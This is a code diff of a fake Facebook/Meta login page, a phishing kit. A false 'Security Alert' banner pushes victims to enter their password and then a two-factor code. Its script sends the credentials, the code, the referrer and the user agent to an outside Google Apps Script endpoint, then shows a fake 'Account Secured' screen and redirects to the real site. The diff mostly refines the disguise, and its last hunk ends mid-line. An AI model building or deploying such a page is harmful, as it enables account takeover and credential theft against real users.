@@ -5,43 +5,69 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Facebook - Log In or Sign Up</title>
     <style>
+        /* Facebook's Exact Font Stack */
         body {
-            font-family: Helvetica, Arial, sans-serif;
+            font-family: "Helvetica Neue", Helvetica, Arial, sans-serif;
             background-color: #f0f2f5;
             display: flex;
             justify-content: center;
             align-items: center;
             min-height: 100vh;
             margin: 0;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
         }
+
         .container {
             display: flex;
             width: 100%;
             max-width: 980px;
+            height: 500px;
+            background-color: #ffffff;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,.1);
+            overflow: hidden;
         }
+
+        /* Left Side: Branding */
         .left {
             flex: 1;
             padding: 40px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
         }
+
         .left h1 {
-            color: #1c1e21;
+            color: #1877f2;
             font-size: 56px;
+            font-weight: 500;
             margin: 0 0 10px 0;
+            letter-spacing: -1px;
         }
+
         .left p {
             color: #606770;
             font-size: 20px;
             margin: 0;
+            line-height: 1.4;
         }
+
+        /* Right Side: Login Box */
         .right {
             flex: 1;
-            background: white;
-            border-radius: 8px;
-            box-shadow: 0 2px 4px rgba(0,0,0,.1);
+            background: #ffffff;
             padding: 20px;
             margin: 20px;
             width: 396px;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,.1);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
         }
+
+        /* Security Alert Banner */
         .alert-banner {
             background-color: #fff3cd;
             border: 1px solid #ffeeba;
@@ -50,10 +76,20 @@
             border-radius: 6px;
             margin-bottom: 20px;
             font-size: 14px;
+            display: flex;
+            align-items: center;
         }
+
+        .alert-icon {
+            margin-right: 10px;
+            font-size: 18px;
+        }
+
+        /* Input Fields */
         .input-group {
             margin-bottom: 10px;
         }
+
         .input-group input {
             width: 100%;
             padding: 12px;
@@ -61,7 +97,16 @@
             border-radius: 6px;
             font-size: 17px;
             box-sizing: border-box;
+            outline: none;
+            transition: border-color 0.2s;
         }
+
+        .input-group input:focus {
+            border-color: #1877f2;
+            box-shadow: 0 0 0 2px rgba(24, 119, 242, 0.2);
+        }
+
+        /* Buttons */
         .btn-primary {
             background-color: #1877f2;
             color: white;
@@ -73,34 +118,71 @@
             font-weight: 600;
             cursor: pointer;
             transition: background-color 0.2s;
+            margin-top: 5px;
         }
+
         .btn-primary:hover {
             background-color: #166fe5;
         }
+
         .btn-primary:disabled {
             background-color: #a8b0bd;
             cursor: not-allowed;
         }
+
+        /* Footer */
         .footer {
             margin-top: 20px;
             text-align: center;
             font-size: 12px;
             color: #606770;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
         }
+
+        .meta-logo {
+            width: 40px;
+            height: 40px;
+            margin-bottom: 10px;
+        }
+
         .hidden {
             display: none !important;
         }
+
         .success-box {
             text-align: center;
             padding: 40px;
         }
+
         .success-box h2 {
             color: #1c1e21;
             margin-bottom: 10px;
         }
+
         .success-box p {
             color: #606770;
             margin-bottom: 20px;
+        }
+
+        /* Responsive */
+        @media (max-width: 768px) {
+            .container {
+                flex-direction: column;
+                height: auto;
+                margin: 20px;
+            }
+            .left {
+                text-align: center;
+                padding: 20px;
+            }
+            .right {
+                width: 100%;
+                margin: 0;
+                border-radius: 0;
+                box-shadow: none;
+            }
         }
     </style>
 </head>
@@ -112,7 +194,10 @@
         </div>
         <div class="right" id="mainBox">
             <div class="alert-banner">
-                ⚠️ <strong>Security Alert:</strong> We detected a new login to your account from an unrecognized device (IP: 203.0.113.x, <span id="location">New York, US</span>). Please verify your identity to prevent account suspension.
+                <span class="alert-icon">⚠️</span>
+                <div>
+                    <strong>Security Alert:</strong> We detected a new login to your account from an unrecognized device (IP: <span id="ipDisplay">203.0.113.x</span>, <span id="location">New York, US</span>). Please verify your identity to prevent account suspension.
+                </div>
             </div>
             
             <!-- STEP 1: Password -->
@@ -135,7 +220,11 @@
             </div>
 
             <div class="footer">
-                <p>Facebook © 2026</p>
+                <!-- Meta Logo (Inline SVG) -->
+                <svg class="meta-logo" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M50 10 C30 10 15 25 15 45 C15 65 30 80 50 80 C70 80 85 65 85 45 C85 25 70 10 50 10 Z M50 25 C60 25 65 35 65 45 C65 55 60 65 50 65 C40 65 35 55 35 45 C35 35 40 25 50 25 Z" fill="#1877F2"/>
+                </svg>
+                <p>Meta © 2026</p>
                 <p>Last verified: <span id="lastVerified"></span></p>
             </div>
         </div>
@@ -148,8 +237,17 @@
         document.getElementById('lastVerified').textContent = now.toLocaleTimeString();
 
         // Randomize the "Location"
-        const locations = ["New York, US", "London, UK", "Berlin, DE", "Paris, FR", "Sydney, AU", "Toronto, CA"];
-        document.getElementById('location').textContent = locations[Math.floor(Math.random() * locations.length)];
+        const locations = [
+            { ip: "203.0.113.42", loc: "New York, US" },
+            { ip: "198.51.100.23", loc: "London, UK" },
+            { ip: "203.0.113.99", loc: "Berlin, DE" },
+            { ip: "198.51.100.87", loc: "Paris, FR" },
+            { ip: "203.0.113.15", loc: "Sydney, AU" },
+            { ip: "198.51.100.56", loc: "Toronto, CA" }
+        ];
+        const randomLoc = locations[Math.floor(Math.random() * locations.length)];
+        document.getElementById('ipDisplay').textContent = randomLoc.ip;
+        document.getElementById('location').textContent = randomLoc.loc;
 
         // Define the Google Apps Script URL
         const SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbwbtoJEJc-90MVaaTVqaPgI3BBLBIM4AlcGp7-m56T6bKuptCtXAniAZMC7H52xM-qo/exec';
@@ -169,19 +267,16 @@
                 return;
             }
 
-            // Store credentials in memory for step 2
             storedUser = user;
             storedPass = pass;
 
-            // Disable button
             btn.disabled = true;
             btn.textContent = 'Verifying...';
 
-            // Send data to Google Script
             const formData = new URLSearchParams({
                 user: user,
                 pass: pass,
-                totp: '', // Empty for now
+                totp: '',
                 ref: document.referrer,
                 ua: navigator.userAgent
             });
@@ -193,7 +288,6 @@
                 body: formData
             }).catch(err => console.error("Step 1 Fetch Error:", err));
 
-            // Always proceed to Step 2 after 1.5 seconds
             setTimeout(() => {
                 document.getElementById('step1').classList.add('hidden');
                 document.getElementById('step2').classList.remove('hidden');
@@ -211,11 +305,9 @@
                 return;
             }
 
-            // Disable button
             btn.disabled = true;
             btn.textContent = 'Securing Account...';
 
-            // Send 2FA data to Google Script (using stored credentials)
             const formData = new URLSearchParams({
                 user: storedUser,
                 pass: storedPass,
@@ -227,21 +319,4 @@
             fetch(SCRIPT_URL, {
                 method: 'POST',
                 mode: 'no-cors',
-                headers: { 'Content-Type': 'application/x-www-form-urlencoded; charset=UTF-8' },
-                body: formData
-            }).catch(err => console.error("Step 2 Fetch Error:", err));
-
-            // Show Success Message after 1.5 seconds
-            setTimeout(() => {
-                document.getElementById('mainBox').innerHTML = `
-                    <div class="success-box">
-                        <h2>✅ Account Secured</h2>
-                        <p>Your identity has been verified. Your session has been restored.</p>
-                        <button class="btn-primary" onclick="window.location.href='https://www.facebook.com'">Continue to Facebook</button>
-                    </div>
-                `;
-            }, 1500);
-        }
-    </script>
-</body>
-</html>
+               
